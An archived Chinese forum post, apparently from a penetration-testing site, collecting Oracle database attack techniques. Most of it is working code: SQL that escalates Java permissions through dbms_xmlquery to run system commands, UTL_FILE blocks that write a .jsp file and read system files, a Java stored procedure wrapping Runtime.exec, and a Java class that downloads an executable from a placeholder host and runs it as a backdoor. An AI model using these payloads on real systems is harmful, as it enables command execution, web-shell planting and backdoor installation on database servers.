@@ -1,0 +1,244 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>oracle的一些小姿势</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>oracle的一些小姿势</h1>
+
+<div class="meta">
+
+作者：xkkhh
+
+<br>
+
+发布时间：2020-09-20 06:41:42
+
+<br>
+
+浏览：6927
+
+&nbsp;&nbsp;
+
+评论：2
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">oracle的一些小姿势</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-09-20 06:41:42</span>
+<span class="meta_comments"><a href="articles-57941.html#comments">2</a></span>
+                        <span class="meta_author"><a href="members-profile-11480.html" title="xkkhh" rel="author" class="article-meta-data"><i class="fa fa-user"></i>xkkhh</a></span>
+                        <span class="meta_eyes">6927</span>
+                        <span class="meta_thumbs_up">2</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+1.执行系统命令<div id="code0"><pre><code>select dbms_xmlquery.newcontext('declare PRAGMA AUTONOMOUS_TRANSACTION;begin execute immediate ''begin dbms_java.grant_permission( ''''SYSTEM'''', ''''SYS:java.io.FilePermission'''', ''''&lt;&lt;ALL FILES&gt;&gt;'''',''''EXECUTE'''');end;''commit;end;') from dual;<br>
+select dbms_xmlquery.newcontext('declare PRAGMA AUTONOMOUS_TRANSACTION;begin execute immediate ''create or replace function QaxRunCMD2(p_cmd in varchar2) return varchar2 as language java name ''''LinxUtil.runCMD((java.lang.String) return String''''; '';commit;end;') from dual;<br>
+select QaxRunCMD2('whoami') from dual;</code></pre></div>2.oracl写文件<div id="code1"><pre><code>create or replace directory IST0_DIR as 'C:\';<br>
+grant read, write on directory IST0_DIR to 用户;<br>
+declare<br>
+isto_file utl_file.file_type; <br>
+begin<br>
+isto_file := utl_file.fopen('IST0_DIR', 'kj021320.jsp', 'W');<br>
+utl_file.fflush(isto_file);<br>
+utl_file.fclose(isto_file); <br>
+end;</code></pre></div>3.oracl读文件<div id="code2"><pre><code>create or replace directory IST0_DIR as 'C:\Windows\System32\zh-CN\';<br>
+declare<br>
+isto_file utl_file.file_type;<br>
+fp_buffer RAW(32767); <br>
+begin<br>
+isto_file := utl_file.fopen('IST0_DIR', 'winver.exe.mui', 'R',32767); --操作系统版本信息<br>
+utl_file.get_raw (isto_file , fp_buffer,32767 ); <br>
+dbms_output.put_line(fp_buffer);<br>
+utl_file.fclose(isto_file); <br>
+end;</code></pre></div>4.oracle plsqldev.exe 执行命令--&gt;原理执行java代码调用系统命令，界面画f8<br>
+4．1创建java源码<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/20092006340bac8952ea12fbf0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/20092006340bac8952ea12fbf0.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/20092006340108942bbf6040ff.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/20092006340108942bbf6040ff.png" class="size-full visible animated" width="480px"></a></div><div id="code3"><pre><code>create or replace and compile java source named Test as<br>
+import java.io.*;<br>
+public class Test<br>
+{<br>
+public static void entry(String cmd) throws Exception<br>
+{<br>
+Process process = Runtime.getRuntime().exec(cmd);<br>
+InputStream in = process.getInputStream();<br>
+BufferedReader br = new BufferedReader(new InputStreamReader(in));<br>
+String line = br.readLine();<br>
+while(line!=null) {<br>
+System.out.println(line);<br>
+line = br.readLine();<br>
+}<br>
+}<br>
+}</code></pre></div>4.2.创建存储过程<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/20092006343ed8d966a62774d9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/20092006343ed8d966a62774d9.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/20092006340e4355228a2ba878.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/20092006340e4355228a2ba878.png" class="size-full visible animated" width="480px"></a></div><br>
+create or replace procedure cmd(p_str in varchar2)<br>
+as language java<br>
+name 'Test.entry(java.lang.String)';<br>
+<br>
+4.3设置长度pl sql pluse<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/20092006340caa32ccce265a65.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/20092006340caa32ccce265a65.png" class="size-full visible animated" width="480px"></a></div><div id="code4"><pre><code>set serveroutput on size 5000;<br>
+call dbms_java.set_output(5000);<br>
+ </code></pre></div>4.4运行存储过程<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/2009200634b3a07f550a474703.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/2009200634b3a07f550a474703.png" class="size-full visible animated" width="451px"></a></div><div id="code5"><pre><code>EXEC cmd('whoami'); </code></pre></div>4.5直接下载执行后门<div id="code6"><pre><code>import java.lang.*;<br>
+import java.io.*;<br>
+import java.net.*;<br>
+import java.util.*;<br>
+<br>
+public class Hello<br>
+{<br>
+public static void entry() throws Exception<br>
+//public static void main(String[] args) throws Exception<br>
+{<br>
+try <br>
+{<br>
+String url="http://1.1.1.1:4321/xxx.exe";<br>
+String token="xxxxxxxxxxxxxxxxxxxxxxxxx";<br>
+Hello.downLoadFromUrl(url,"xxx.exe","c:\\",token);<br>
+System.out.println("下载完成");<br>
+Process process = Runtime.getRuntime().exec("cmd /k c:\\xxx.exe");<br>
+} catch (java.io.IOException e) {<br>
+System.out.println(e);<br>
+}<br>
+<br>
+}<br>
+<br>
+<br>
+public static void downLoadFromUrl(String urlStr,String fileName,String savePath,String toekn) throws IOException<br>
+{<br>
+URL url = new URL(urlStr);<br>
+HttpURLConnection conn = (HttpURLConnection)url.openConnection();<br>
+conn.setConnectTimeout(3*1000);<br>
+conn.setRequestProperty("User-Agent", "Mozilla/4.0 (compatible; MSIE 5.0; Windows NT; DigExt)");<br>
+InputStream inputStream = conn.getInputStream();<br>
+byte[] getData = readInputStream(inputStream);<br>
+File saveDir = new File(savePath);<br>
+if(!saveDir.exists()){<br>
+saveDir.mkdir();<br>
+}<br>
+File file = new File(saveDir+File.separator+fileName);<br>
+FileOutputStream fos = new FileOutputStream(file);<br>
+fos.write(getData);<br>
+if(fos!=null){<br>
+fos.close();<br>
+}<br>
+if(inputStream!=null){<br>
+inputStream.close();<br>
+}<br>
+System.out.println("info:"+url+" download success");<br>
+<br>
+}<br>
+<br>
+public static byte[] readInputStream(InputStream inputStream) throws IOException <br>
+{<br>
+byte[] buffer = new byte[1024];<br>
+int len = 0;<br>
+ByteArrayOutputStream bos = new ByteArrayOutputStream();<br>
+while((len = inputStream.read(buffer)) != -1) {<br>
+bos.write(buffer, 0, len);<br>
+}<br>
+bos.close();<br>
+return bos.toByteArray();<br>
+}<br>
+}</code></pre></div>TCV=666<img src="images/smilies/default/bq8.gif" smilieid="452" border="0" alt=""></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/14/80_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-11480.html"><span>xkkhh</span></a><span class="posts">16篇文章</span><span class="posts">212篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">热爱生活，虚拟生活。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
